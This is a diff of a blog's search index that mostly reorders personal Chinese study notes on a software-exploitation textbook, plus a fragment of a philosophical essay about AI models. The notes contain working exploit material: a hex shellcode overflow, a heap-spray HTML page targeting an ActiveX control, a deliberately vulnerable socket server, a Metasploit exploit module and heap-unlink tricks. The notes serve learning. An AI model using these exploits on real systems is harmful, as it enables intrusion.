@@ -5,6 +5,7 @@
     <url>/2026/12/14/%E8%AE%B8%E6%84%BF%E6%9C%BA%E5%90%8E%E7%9A%84%E8%8D%92%E6%BC%A0/</url>
     <content><![CDATA[随着接连不断的SOTA模型的发布，“许愿机”式的大模型已经完全充盈了人们的生活：无缝平滑的能指链被空心的陈述主体无休止地抛出，快速回应着主体的要求——这也让后现代主体沉溺于转瞬即逝的享乐，并不断捕获下一个lathouse。对大模型的批评已经逐渐从“做得不够好，响应不够及时”而转向“做得太好，推进太快”，但这给人带来的并不仅仅是“模型取代人们职能”的焦虑&#x2F;压迫感，更是无阻碍获得上手状态带来的对过度完美的伪母性大他者的绝对臣服与精神病理化。
 以gpt-6.3 astra为代表的2026年底出来的一批SOTA模型为周围世界带来了一种前所未有的“超上手状态”，人机交互已经从还需要人进行harness架构调优、RAGS&#x2F;知识库&#x2F;skills沉淀等工作，彻底跃迁至模型完全自主甚至超出人query控制的模式——仅需给基模提供cli+网络的能力，便可以在人一句极其模糊的要求下（过分）实现人的要求。为主体带来超上手状态的模型将领会、寻视、分解的操劳流程扁平化为光滑的无筹划的攫取。当用具被主体恰到好处的使用时，它处于极远极近的上手状态——用具本身消隐于意向之外，融入流畅的行动之流，唯有当用具不趁手，即人机交互发生摩擦、断裂，用具才猛然作为具备孤立属性的客体浮现为现成状态，迫使主体从无反思的沉沦中抽离，进行清醒审视与理论反省。换言之，正是用具的阻力、故障与摩擦，让无根的主体能在涌现而来的周围世界中照亮因缘整体，并在裂隙处展开自身的筹划与意义。而SOTA模型不再等待故障发生以唤醒主体的现成化反思，而是主动化解阻力、自行解决故障，将此在的操劳压缩为一个模糊的初始提示词与事后的被动验收。此在的意义扭结发生了松动，主体的自我认同变得模糊，以至于彻底丧失了察觉任何东西已然失落的感觉。
+在俄狄浦斯第一阶段，婴儿活在
 ]]></content>
       <tags>
         <tag>精神分析</tag>
@@ -6503,8 +6504,8 @@ u32 pid = bpf_get_current_pid_tgid();
 ]]></content>
       <tags>
         <tag>笔记</tag>
-        <tag>风水学</tag>
         <tag>道教</tag>
+        <tag>风水学</tag>
       </tags>
   </entry>
   <entry>
@@ -9509,24 +9510,27 @@ from 12.4  利用可执行内存挑战 DEP#include &lt;stdlib.h&gt;#include &lt;
       </tags>
   </entry>
   <entry>
-    <title>note chapter 14</title>
-    <url>/2023/10/16/0day-14/</url>
-    <content><![CDATA[notes about chapter 14from 14.1开启SEHOP：
-手工在注册表中HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\SessionManager\kernel找到DisableExceptionChainValidation项，将该值设置为0，即可启用SEHOP。
+    <title>note chapter 13</title>
+    <url>/2023/10/16/0day-13/</url>
+    <content><![CDATA[notes about chapter13from 13.2 攻击未启用 ASLR 的模块from 13.3 利用部分覆盖进行定位内存地址
 
+codes:
+#include&lt;string.h&gt;#include&quot;stdlib.h&quot; char shellcode[]=&quot;\xFC\x68\x6A\x0A\x38\x1E\x68\x63\x89\xD1\x4F\x68\x32\x74\x91\x0C&quot;&quot;\x8B\xF4\x8D\x7E\xF4\x33\xDB\xB7\x04\x2B\xE3\x66\xBB\x33\x32\x53&quot;&quot;\x68\x75\x73\x65\x72\x54\x33\xD2\x64\x8B\x5A\x30\x8B\x4B\x0C\x8B&quot;&quot;\x49\x1C\x8B\x09\x8B\x69\x08\xAD\x3D\x6A\x0A\x38\x1E\x75\x05\x95&quot;&quot;\xFF\x57\xF8\x95\x60\x8B\x45\x3C\x8B\x4C\x05\x78\x03\xCD\x8B\x59&quot;&quot;\x20\x03\xDD\x33\xFF\x47\x8B\x34\xBB\x03\xF5\x99\x0F\xBE\x06\x3A&quot;&quot;\xC4\x74\x08\xC1\xCA\x07\x03\xD0\x46\xEB\xF1\x3B\x54\x24\x1C\x75&quot;&quot;\xE4\x8B\x59\x24\x03\xDD\x66\x8B\x3C\x7B\x8B\x59\x1C\x03\xDD\x03&quot;&quot;\x2C\xBB\x95\x5F\xAB\x57\x61\x3D\x6A\x0A\x38\x1E\x75\xA9\x33\xDB&quot;&quot;\x53\x68\x77\x65\x73\x74\x68\x66\x61\x69\x6C\x8B\xC4\x53\x50\x50&quot;&quot;\x53\xFF\x57\xFC\x53\xFF\x57\xF8&quot;//168&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;//176&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;//256&quot;\x90\x90\x90\x90&quot;&quot;\x90\x90&quot;;char * test()&#123;	char tt[256]; 	memcpy(tt,shellcode,262); 	_asm int 3;	return tt;&#125;int main()&#123;	char temp[200]; 	test();	return 0;&#125;
 
-SEHOP的原理对SEH链进行检查，检查链表的最后一项是否为系统固定的终极异常处理函数，若是则表明SEH链完整，否则就有可能发生SEH覆盖攻击。
-验证代码：
-if (process_flags &amp; 0x40 == 0) &#123;   //如果没有 SEH 记录则不进行检测    if (record != 0xFFFFFFFF) &#123;        //开始检测         do &#123;            if (record &lt; stack_bottom || record &gt; stack_top)// SEH 记录必须位于栈中                goto corruption;            if ((char*)record + sizeof(EXCEPTION_REGISTRATION) &gt; stack_top)            //SEH 记录结构需完全在栈中                goto corruption;            if ((record &amp; 3) != 0)       //SEH 记录必须 4 字节对齐                goto corruption;            handler = record-&gt;handler;            if (handler &gt;= stack_bottom &amp;&amp; handler &lt; stack_top)            //异常处理函数地址不能位于栈中                 goto corruption;                        record = record-&gt;next;        &#125;while (record != 0xFFFFFFFF);   //遍历 S.E.H 链        if ((TEB-&gt;word_at_offset_0xFCA &amp; 0x200) != 0) &#123;            if (handler != &amp;FinalExceptionHandler)                goto corruption;        &#125;    &#125;&#125;
+覆盖完成后：
+eax-&gt;shellcode起始地址：
 
-书中介绍了三种攻击方法：
-（1）不去攻击 S.E.H，而是攻击函数返回地址或者虚函数等。
-（2）利用未启用 SEHOP 的模块。
-（3）伪造 S.E.H 链。
-from 14.5 伪造 S.E.H 链表前提：系统的ASLR不能启用
-纯理论，在实际生产中，DEP以及ASLR均开启的情况下很难成功。
-参考：https://bbs.pediy.com/thread-104707.htm
-]]></content>
+由于aslr只是让基址进行了随机化，所以可以用off by one的思路将地址的后两个字节覆盖，从而运行在随机化的基址基础上的偏移的指令，此时覆盖了最后两个字节：
+
+所以只要在能覆盖的地址范围内找到类似jmp eax的指令即可。
+找到的指令：  
+Log data, 条目 742 地址=000A141C 消息=Found  CALL EAX at 0xa141c     Module:  C:\Users\admin\Desktop\0day\exp398\Release\exp398.exe
+
+使用第一个”\x1C\x14”即可。
+
+13.4  利用 Heap spray 技术定位内存地址&lt;html&gt;	&lt;body&gt;		&lt;script&gt;		var nops = unescape(&quot;%u9090%u9090&quot;);		var shellcode=	&quot;\u68fc\u0a6a\u1e38\u6368\ud189\u684f\u7432\u0c91\uf48b\u7e8d\u33f4\ub7db\u2b04\u66e3\u33bb\u5332\u7568\u6573\u5472\ud233\u8b64\u305a\u4b8b\u8b0c\u1c49\u098b\u698b\uad08\u6a3d\u380a\u751e\u9505\u57ff\u95f8\u8b60\u3c45\u4c8b\u7805\ucd03\u598b\u0320\u33dd\u47ff\u348b\u03bb\u99f5\ube0f\u3a06\u74c4\uc108\u07ca\ud003\ueb46\u3bf1\u2454\u751c\u8be4\u2459\udd03\u8b66\u7b3c\u598b\u031c\u03dd\ubb2c\u5f95\u57ab\u3d61\u0a6a\u1e38\ua975\udb33\u6853\u6577\u7473\u6668\u6961\u8b6c\u53c4\u5050\uff53\ufc57\uff53\uf857&quot;;		while (nops.length &lt; 0x100000)			nops += nops;		nops=nops.substring(0,0x100000/2-32/2-4/2-2/2-shellcode.length); nops=nops+shellcode;		var memory = new Array(); 		for (var i=0;i&lt;200;i++)			memory[i] += nops;		&lt;/script&gt;		&lt;object classid=&quot;clsid:DA30E427-9F4A-4353-A2D8-178BC2EEE6EC&quot; id=&quot;test&quot;&gt; &lt;/object&gt;		&lt;script&gt;		var s = &quot;\u9090&quot;;		while (s.length &lt; 54) &#123; s += &quot;\u9090&quot;;		&#125; 		s+=&quot;\u0C0C\u0C0C&quot;;		test.test(s);		&lt;/script&gt;	&lt;/body&gt;&lt;/html&gt;
+
+13.5  利用 Java applet heap spray 技术定位内存地址13.6 为 .NET 控件禁用ASLR]]></content>
       <categories>
         <category>0 Day 笔记</category>
       </categories>
@@ -9673,36 +9677,6 @@ xor ebx,ebxpush ebxpush 74736577push 6C696166mov eax,esppush ebxpush eaxpush eax
       </tags>
   </entry>
   <entry>
-    <title>note chapter 13</title>
-    <url>/2023/10/16/0day-13/</url>
-    <content><![CDATA[notes about chapter13from 13.2 攻击未启用 ASLR 的模块from 13.3 利用部分覆盖进行定位内存地址
-
-codes:
-#include&lt;string.h&gt;#include&quot;stdlib.h&quot; char shellcode[]=&quot;\xFC\x68\x6A\x0A\x38\x1E\x68\x63\x89\xD1\x4F\x68\x32\x74\x91\x0C&quot;&quot;\x8B\xF4\x8D\x7E\xF4\x33\xDB\xB7\x04\x2B\xE3\x66\xBB\x33\x32\x53&quot;&quot;\x68\x75\x73\x65\x72\x54\x33\xD2\x64\x8B\x5A\x30\x8B\x4B\x0C\x8B&quot;&quot;\x49\x1C\x8B\x09\x8B\x69\x08\xAD\x3D\x6A\x0A\x38\x1E\x75\x05\x95&quot;&quot;\xFF\x57\xF8\x95\x60\x8B\x45\x3C\x8B\x4C\x05\x78\x03\xCD\x8B\x59&quot;&quot;\x20\x03\xDD\x33\xFF\x47\x8B\x34\xBB\x03\xF5\x99\x0F\xBE\x06\x3A&quot;&quot;\xC4\x74\x08\xC1\xCA\x07\x03\xD0\x46\xEB\xF1\x3B\x54\x24\x1C\x75&quot;&quot;\xE4\x8B\x59\x24\x03\xDD\x66\x8B\x3C\x7B\x8B\x59\x1C\x03\xDD\x03&quot;&quot;\x2C\xBB\x95\x5F\xAB\x57\x61\x3D\x6A\x0A\x38\x1E\x75\xA9\x33\xDB&quot;&quot;\x53\x68\x77\x65\x73\x74\x68\x66\x61\x69\x6C\x8B\xC4\x53\x50\x50&quot;&quot;\x53\xFF\x57\xFC\x53\xFF\x57\xF8&quot;//168&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;//176&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;&quot;\x90\x90\x90\x90\x90\x90\x90\x90&quot;//256&quot;\x90\x90\x90\x90&quot;&quot;\x90\x90&quot;;char * test()&#123;	char tt[256]; 	memcpy(tt,shellcode,262); 	_asm int 3;	return tt;&#125;int main()&#123;	char temp[200]; 	test();	return 0;&#125;
-
-覆盖完成后：
-eax-&gt;shellcode起始地址：
-
-由于aslr只是让基址进行了随机化，所以可以用off by one的思路将地址的后两个字节覆盖，从而运行在随机化的基址基础上的偏移的指令，此时覆盖了最后两个字节：
-
-所以只要在能覆盖的地址范围内找到类似jmp eax的指令即可。
-找到的指令：  
-Log data, 条目 742 地址=000A141C 消息=Found  CALL EAX at 0xa141c     Module:  C:\Users\admin\Desktop\0day\exp398\Release\exp398.exe
-
-使用第一个”\x1C\x14”即可。
-
-13.4  利用 Heap spray 技术定位内存地址&lt;html&gt;	&lt;body&gt;		&lt;script&gt;		var nops = unescape(&quot;%u9090%u9090&quot;);		var shellcode=	&quot;\u68fc\u0a6a\u1e38\u6368\ud189\u684f\u7432\u0c91\uf48b\u7e8d\u33f4\ub7db\u2b04\u66e3\u33bb\u5332\u7568\u6573\u5472\ud233\u8b64\u305a\u4b8b\u8b0c\u1c49\u098b\u698b\uad08\u6a3d\u380a\u751e\u9505\u57ff\u95f8\u8b60\u3c45\u4c8b\u7805\ucd03\u598b\u0320\u33dd\u47ff\u348b\u03bb\u99f5\ube0f\u3a06\u74c4\uc108\u07ca\ud003\ueb46\u3bf1\u2454\u751c\u8be4\u2459\udd03\u8b66\u7b3c\u598b\u031c\u03dd\ubb2c\u5f95\u57ab\u3d61\u0a6a\u1e38\ua975\udb33\u6853\u6577\u7473\u6668\u6961\u8b6c\u53c4\u5050\uff53\ufc57\uff53\uf857&quot;;		while (nops.length &lt; 0x100000)			nops += nops;		nops=nops.substring(0,0x100000/2-32/2-4/2-2/2-shellcode.length); nops=nops+shellcode;		var memory = new Array(); 		for (var i=0;i&lt;200;i++)			memory[i] += nops;		&lt;/script&gt;		&lt;object classid=&quot;clsid:DA30E427-9F4A-4353-A2D8-178BC2EEE6EC&quot; id=&quot;test&quot;&gt; &lt;/object&gt;		&lt;script&gt;		var s = &quot;\u9090&quot;;		while (s.length &lt; 54) &#123; s += &quot;\u9090&quot;;		&#125; 		s+=&quot;\u0C0C\u0C0C&quot;;		test.test(s);		&lt;/script&gt;	&lt;/body&gt;&lt;/html&gt;
-
-13.5  利用 Java applet heap spray 技术定位内存地址13.6 为 .NET 控件禁用ASLR]]></content>
-      <categories>
-        <category>0 Day 笔记</category>
-      </categories>
-      <tags>
-        <tag>笔记</tag>
-        <tag>漏洞分析</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>note chapter 25</title>
     <url>/2023/10/16/0day-25/</url>
     <content><![CDATA[notes about chapter 25from 25.2下断点的技巧畸形RetAddr断点所谓畸形 RetAddr断点，就是将POC中溢出后覆盖的函数返回地址修改为一个非法地址（例如 0xFFFFFFFF），在调试POC时能够触发一个非法内存访问的错误，使得调试器中断下来。
@@ -9828,23 +9802,23 @@ xchg eax,reg 交换eax 和其他寄存器中的值lodsd 把esi 指向的一个dw
       </tags>
   </entry>
   <entry>
-    <title>note chapter 4</title>
-    <url>/2023/10/16/0day-4/</url>
-    <content><![CDATA[notes abouter chapter 4本章基本就是教怎么使用msfconsole的。
-from 4.3shellcode测试：  
+    <title>note chapter 14</title>
+    <url>/2023/10/16/0day-14/</url>
+    <content><![CDATA[notes about chapter 14from 14.1开启SEHOP：
+手工在注册表中HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\SessionManager\kernel找到DisableExceptionChainValidation项，将该值设置为0，即可启用SEHOP。
 
 
-from 4.4Ruby 简要学习。首先hello world，这里有坑，t.rb要在msf_root&#x2F;bin目录下创建，要到msf_root&#x2F;bin的目录下打开msfconsole，然后输入的指令是：
-ruby t.rb
-如图：
-from 4.6触发漏洞的server代码：
-#include&lt;iostream.h&gt;#include&lt;winsock2.h&gt;#pragma comment(lib, &quot;ws2_32.lib&quot;)void msg_display(char * buf)&#123;	char msg[200];	strcpy(msg,buf);// overflow here, copy 0x200 to 200	cout&lt;&lt;&quot;********************&quot;&lt;&lt;endl;	cout&lt;&lt;&quot;received:&quot;&lt;&lt;endl;	cout&lt;&lt;msg&lt;&lt;endl;&#125;void main()&#123;	int sock,msgsock,lenth,receive_len;	struct sockaddr_in sock_server,sock_client;	char buf[0x200]; //noticed it is 0x200	WSADATA wsa;	WSAStartup(MAKEWORD(1,1),&amp;wsa);	if((sock=socket(AF_INET,SOCK_STREAM,0))&lt;0)	&#123;		cout&lt;&lt;sock&lt;&lt;&quot;socket creating error!&quot;&lt;&lt;endl;		exit(1);	&#125;	sock_server.sin_family=AF_INET;	sock_server.sin_port=htons(7777);	sock_server.sin_addr.s_addr=htonl(INADDR_ANY);	if(bind(sock,(struct sockaddr*)&amp;sock_server,sizeof(sock_server)))	&#123;		cout&lt;&lt;&quot;binging stream socket error!&quot;&lt;&lt;endl;	&#125;	cout&lt;&lt;&quot;**************************************&quot;&lt;&lt;endl;	cout&lt;&lt;&quot; exploit target server 1.0 &quot;&lt;&lt;endl;	cout&lt;&lt;&quot;**************************************&quot;&lt;&lt;endl;	listen(sock,4);	lenth=sizeof(struct sockaddr);	do&#123;		msgsock=accept(sock,(struct sockaddr*)&amp;sock_client,(int*)&amp;lenth);		if(msgsock==-1)		&#123;			cout&lt;&lt;&quot;accept error!&quot;&lt;&lt;endl;			break;		&#125;		else		do		&#123;			memset(buf,0,sizeof(buf));			if((receive_len=recv(msgsock,buf,sizeof(buf),0))&lt;0)			&#123;				cout&lt;&lt;&quot;reading stream message erro!&quot;&lt;&lt;endl;				receive_len=0;			&#125;			msg_display(buf);//trigged the overflow 0X200&gt;200		&#125;while(receive_len);		closesocket(msgsock);	&#125;while(1);	WSACleanup();&#125;
+SEHOP的原理对SEH链进行检查，检查链表的最后一项是否为系统固定的终极异常处理函数，若是则表明SEH链完整，否则就有可能发生SEH覆盖攻击。
+验证代码：
+if (process_flags &amp; 0x40 == 0) &#123;   //如果没有 SEH 记录则不进行检测    if (record != 0xFFFFFFFF) &#123;        //开始检测         do &#123;            if (record &lt; stack_bottom || record &gt; stack_top)// SEH 记录必须位于栈中                goto corruption;            if ((char*)record + sizeof(EXCEPTION_REGISTRATION) &gt; stack_top)            //SEH 记录结构需完全在栈中                goto corruption;            if ((record &amp; 3) != 0)       //SEH 记录必须 4 字节对齐                goto corruption;            handler = record-&gt;handler;            if (handler &gt;= stack_bottom &amp;&amp; handler &lt; stack_top)            //异常处理函数地址不能位于栈中                 goto corruption;                        record = record-&gt;next;        &#125;while (record != 0xFFFFFFFF);   //遍历 S.E.H 链        if ((TEB-&gt;word_at_offset_0xFCA &amp; 0x200) != 0) &#123;            if (handler != &amp;FinalExceptionHandler)                goto corruption;        &#125;    &#125;&#125;
 
-这里就是buff设置了0x200，而display的是200，可能在display buff的时候出发栈溢出。
-这里的exp：
-#! /usr/bin/env rubyrequire &#x27;msf/core&#x27;class Metasploit3 &lt; Msf::Exploit::Remote    include Msf::Exploit::Remote::Tcp    def initialize(info=&#123;&#125;)        super(update_info(info,            &#x27;Name&#x27; =&gt; &#x27;failwest_test&#x27;,            &#x27;Platform&#x27; =&gt; &#x27;win&#x27;,            &#x27;Targets&#x27; =&gt; [                [&#x27;Windows 2000&#x27;, &#123;&#x27;Ret&#x27; =&gt; 0x7c86467b &#125; ],                [&#x27;Windows XP SP2&#x27;,&#123;&#x27;Ret&#x27; =&gt; 0x7c86467b &#125; ]                ],            &#x27;Payload&#x27; =&gt; &#123;                &#x27;Space&#x27; =&gt; 200,                &#x27;BadChars&#x27; =&gt; &quot;\x00&quot;,                &#125;            )        )    end        def exploit        connect        attack_buf = &#x27;a&#x27;*200 + [target[&#x27;Ret&#x27;]].pack(&#x27;V&#x27;) + payload.encoded        sock.put(attack_buf)        handler        disconnect    end #end of exploit defend
-我使用了kernell32.dll里的jmp esp：0x7c86467b使用验证，这里payloads无法使用，有空用linux下的msf再试一下：
-至此chapter 4学习完毕。
+书中介绍了三种攻击方法：
+（1）不去攻击 S.E.H，而是攻击函数返回地址或者虚函数等。
+（2）利用未启用 SEHOP 的模块。
+（3）伪造 S.E.H 链。
+from 14.5 伪造 S.E.H 链表前提：系统的ASLR不能启用
+纯理论，在实际生产中，DEP以及ASLR均开启的情况下很难成功。
+参考：https://bbs.pediy.com/thread-104707.htm
 ]]></content>
       <categories>
         <category>0 Day 笔记</category>
@@ -10059,19 +10033,23 @@ PEB中线程同步函数。
       </tags>
   </entry>
   <entry>
-    <title>note chapter 8</title>
-    <url>/2023/10/16/0day-8/</url>
-    <content><![CDATA[note about chapter 8from 8.1 format string测试程序的堆栈情况：
+    <title>note chapter 4</title>
+    <url>/2023/10/16/0day-4/</url>
+    <content><![CDATA[notes abouter chapter 4本章基本就是教怎么使用msfconsole的。
+from 4.3shellcode测试：  
 
 
+from 4.4Ruby 简要学习。首先hello world，这里有坑，t.rb要在msf_root&#x2F;bin目录下创建，要到msf_root&#x2F;bin的目录下打开msfconsole，然后输入的指令是：
+ruby t.rb
+如图：
+from 4.6触发漏洞的server代码：
+#include&lt;iostream.h&gt;#include&lt;winsock2.h&gt;#pragma comment(lib, &quot;ws2_32.lib&quot;)void msg_display(char * buf)&#123;	char msg[200];	strcpy(msg,buf);// overflow here, copy 0x200 to 200	cout&lt;&lt;&quot;********************&quot;&lt;&lt;endl;	cout&lt;&lt;&quot;received:&quot;&lt;&lt;endl;	cout&lt;&lt;msg&lt;&lt;endl;&#125;void main()&#123;	int sock,msgsock,lenth,receive_len;	struct sockaddr_in sock_server,sock_client;	char buf[0x200]; //noticed it is 0x200	WSADATA wsa;	WSAStartup(MAKEWORD(1,1),&amp;wsa);	if((sock=socket(AF_INET,SOCK_STREAM,0))&lt;0)	&#123;		cout&lt;&lt;sock&lt;&lt;&quot;socket creating error!&quot;&lt;&lt;endl;		exit(1);	&#125;	sock_server.sin_family=AF_INET;	sock_server.sin_port=htons(7777);	sock_server.sin_addr.s_addr=htonl(INADDR_ANY);	if(bind(sock,(struct sockaddr*)&amp;sock_server,sizeof(sock_server)))	&#123;		cout&lt;&lt;&quot;binging stream socket error!&quot;&lt;&lt;endl;	&#125;	cout&lt;&lt;&quot;**************************************&quot;&lt;&lt;endl;	cout&lt;&lt;&quot; exploit target server 1.0 &quot;&lt;&lt;endl;	cout&lt;&lt;&quot;**************************************&quot;&lt;&lt;endl;	listen(sock,4);	lenth=sizeof(struct sockaddr);	do&#123;		msgsock=accept(sock,(struct sockaddr*)&amp;sock_client,(int*)&amp;lenth);		if(msgsock==-1)		&#123;			cout&lt;&lt;&quot;accept error!&quot;&lt;&lt;endl;			break;		&#125;		else		do		&#123;			memset(buf,0,sizeof(buf));			if((receive_len=recv(msgsock,buf,sizeof(buf),0))&lt;0)			&#123;				cout&lt;&lt;&quot;reading stream message erro!&quot;&lt;&lt;endl;				receive_len=0;			&#125;			msg_display(buf);//trigged the overflow 0X200&gt;200		&#125;while(receive_len);		closesocket(msgsock);	&#125;while(1);	WSACleanup();&#125;
 
-此时首先入栈的格式化字符串读取前面进入栈的两个数：44（0x2C），77（0x4D）。但是第二个格式化字符串参数没有数据列表，于是顺着栈往下读，就是4218928（0x00406030）以及44（0x2C），若是继续读取就是77（0x4D）。
-
-常见的格式化字符串漏洞：
-int printf( const char* format [, argument]... );int wprintf( const wchar_t* format [, argument]... );int fprintf( FILE* stream, const char* format [, argument ]...);int fwprintf( FILE* stream, const wchar_t* format [, argument ]...);int sprintf( char *buffer, const char *format [, argument] ... );int swprintf( wchar_t *buffer, const wchar_t *format[, argument] ... );int vprintf( const char *format, va_list argptr );int vwprintf( const wchar_t *format, va_list argptr );int vfprintf( FILE *stream, const char *format, va_list argptr );int vfwprintf( FILE *stream, const wchar_t *format, va_list argptr );int vsprintf( char *buffer, const char *format, va_list argptr );int vswprintf( wchar_t *buffer, const wchar_t *format, va_list argptr );
-
-from 8.2 injection见这里
-第七章的windows mobile早就被淘汰了。这一章的大部分都是些web相关的，曾经都已经学习大致。
+这里就是buff设置了0x200，而display的是200，可能在display buff的时候出发栈溢出。
+这里的exp：
+#! /usr/bin/env rubyrequire &#x27;msf/core&#x27;class Metasploit3 &lt; Msf::Exploit::Remote    include Msf::Exploit::Remote::Tcp    def initialize(info=&#123;&#125;)        super(update_info(info,            &#x27;Name&#x27; =&gt; &#x27;failwest_test&#x27;,            &#x27;Platform&#x27; =&gt; &#x27;win&#x27;,            &#x27;Targets&#x27; =&gt; [                [&#x27;Windows 2000&#x27;, &#123;&#x27;Ret&#x27; =&gt; 0x7c86467b &#125; ],                [&#x27;Windows XP SP2&#x27;,&#123;&#x27;Ret&#x27; =&gt; 0x7c86467b &#125; ]                ],            &#x27;Payload&#x27; =&gt; &#123;                &#x27;Space&#x27; =&gt; 200,                &#x27;BadChars&#x27; =&gt; &quot;\x00&quot;,                &#125;            )        )    end        def exploit        connect        attack_buf = &#x27;a&#x27;*200 + [target[&#x27;Ret&#x27;]].pack(&#x27;V&#x27;) + payload.encoded        sock.put(attack_buf)        handler        disconnect    end #end of exploit defend
+我使用了kernell32.dll里的jmp esp：0x7c86467b使用验证，这里payloads无法使用，有空用linux下的msf再试一下：
+至此chapter 4学习完毕。
 ]]></content>
       <categories>
         <category>0 Day 笔记</category>
@@ -10161,6 +10139,29 @@ void off_by_one(char * input)
 可以看到再加一个字节的data也远到不了ebp的位置。
 from 6.3调试结果如下：运行后，虚函数定位到了0x0040881C，也就是shellcode的起始地址：  
 from 6.4简单来说就是用nop区域覆盖掉0x0C0C0C0C，然后当EIP运行到这里的时候，就会继续往下走，走到shellcode的地方。
+]]></content>
+      <categories>
+        <category>0 Day 笔记</category>
+      </categories>
+      <tags>
+        <tag>笔记</tag>
+        <tag>漏洞分析</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>note chapter 8</title>
+    <url>/2023/10/16/0day-8/</url>
+    <content><![CDATA[note about chapter 8from 8.1 format string测试程序的堆栈情况：
+
+
+
+此时首先入栈的格式化字符串读取前面进入栈的两个数：44（0x2C），77（0x4D）。但是第二个格式化字符串参数没有数据列表，于是顺着栈往下读，就是4218928（0x00406030）以及44（0x2C），若是继续读取就是77（0x4D）。
+
+常见的格式化字符串漏洞：
+int printf( const char* format [, argument]... );int wprintf( const wchar_t* format [, argument]... );int fprintf( FILE* stream, const char* format [, argument ]...);int fwprintf( FILE* stream, const wchar_t* format [, argument ]...);int sprintf( char *buffer, const char *format [, argument] ... );int swprintf( wchar_t *buffer, const wchar_t *format[, argument] ... );int vprintf( const char *format, va_list argptr );int vwprintf( const wchar_t *format, va_list argptr );int vfprintf( FILE *stream, const char *format, va_list argptr );int vfwprintf( FILE *stream, const wchar_t *format, va_list argptr );int vsprintf( char *buffer, const char *format, va_list argptr );int vswprintf( wchar_t *buffer, const wchar_t *format, va_list argptr );
+
+from 8.2 injection见这里
+第七章的windows mobile早就被淘汰了。这一章的大部分都是些web相关的，曾经都已经学习大致。
 ]]></content>
       <categories>
         <category>0 Day 笔记</category>
@@ -12198,7 +12199,7 @@ unlink()是用来把chunk移出bin用的，从double linked list移除
 如果有overflow可以覆盖到某个chunk q的pre size,free q时可以控制unlink(p)的p
 使得o的内容也可控
 利用unlink机制造成dword shoot：
-FD&#x3D;p-&gt;fd&#x3D;&#x66;&#114;&#101;&#x65;&#64;&#x67;&#x6f;&#x74;&#x2e;&#x70;&#108;&#x74;&#45;&#x30;&#x78;&#x31;&#x38;
+FD&#x3D;p-&gt;fd&#x3D;&#x66;&#114;&#101;&#x65;&#64;&#x67;&#x6f;&#116;&#x2e;&#x70;&#x6c;&#116;&#x2d;&#x30;&#120;&#49;&#56;
 BK&#x3D;p-&gt;bk&#x3D;shellcode
 
 
@@ -12489,7 +12490,7 @@ char *__cdecl sub_100010B3(char *a1)&#123;  char *v2; // [esp+0h] [ebp-4h]  v2 =
 sub_10001097将读取的内容进行数学运算：
 int __cdecl sub_10001097(char a1, unsigned __int8 a2)&#123;  return a1 ^ (666 * a2 &gt;&gt; 4);&#125;
 
-将Lab11-02.ini中的内容按照上述逻辑解密得出”&#98;&#x69;&#108;&#108;&#x79;&#64;&#109;&#97;&#x6c;&#119;&#97;&#114;&#x65;&#x61;&#x6e;&#97;&#x6c;&#121;&#115;&#105;&#x73;&#x62;&#111;&#111;&#107;&#46;&#99;&#x6f;&#109;“： 
+将Lab11-02.ini中的内容按照上述逻辑解密得出”&#98;&#x69;&#108;&#x6c;&#x79;&#x40;&#x6d;&#97;&#108;&#119;&#x61;&#114;&#101;&#97;&#x6e;&#x61;&#108;&#121;&#115;&#x69;&#115;&#98;&#111;&#x6f;&#107;&#46;&#x63;&#x6f;&#x6d;“： 
 #include&lt;iostream&gt;#include&lt;cstring&gt;using namespace std;char test(char a1,int a2) &#123;	return a1 ^ (666 * a2 &gt;&gt; 4);&#125;int main() &#123;	char *ptr = &quot;CHMMXaL@MV@SD@O@MXRHRCNNJBNL&quot;;	for (int i = 0; i &lt; strlen(ptr); ++i) &#123;		cout &lt;&lt; test(ptr[i], 0x32);	&#125;	cout &lt;&lt; endl;&#125;
 
 
@@ -12531,7 +12532,7 @@ sub_1000113D函数是跳板首先要去的函数。
 sub_1000113D函数首先判断send的字符串中是否有”RCPT TO:”的字符串，即调用send的方法是否为一个SMTP协议的方法：
 if ( strstr(Str, SubStr) )                    // RCPT TO:  &#123;    v4 = strlen(::Str);    memcpy(Dst, aRcptTo_1, v4);    v5 = strlen(aRcptTo_2);    memcpy(&amp;Dst[v5], email_address_100034A0, 0x101u);    strcat(Dst, Source);    v6 = strlen(Dst);    trampoline_10003484(a1, Dst, v6, a4);  &#125;
 
-然后会向先前解密得到的地址”&#98;&#105;&#x6c;&#x6c;&#121;&#x40;&#x6d;&#x61;&#108;&#x77;&#x61;&#114;&#101;&#x61;&#110;&#x61;&#108;&#x79;&#x73;&#105;&#115;&#x62;&#111;&#x6f;&#x6b;&#46;&#x63;&#x6f;&#x6d;“发送send发送的邮件。
+然后会向先前解密得到的地址”&#x62;&#105;&#x6c;&#108;&#x79;&#64;&#109;&#x61;&#x6c;&#x77;&#97;&#114;&#x65;&#97;&#x6e;&#x61;&#108;&#x79;&#x73;&#x69;&#x73;&#98;&#x6f;&#111;&#107;&#x2e;&#99;&#x6f;&#x6d;“发送send发送的邮件。
 然后调用跳板指令调用正确的send函数：
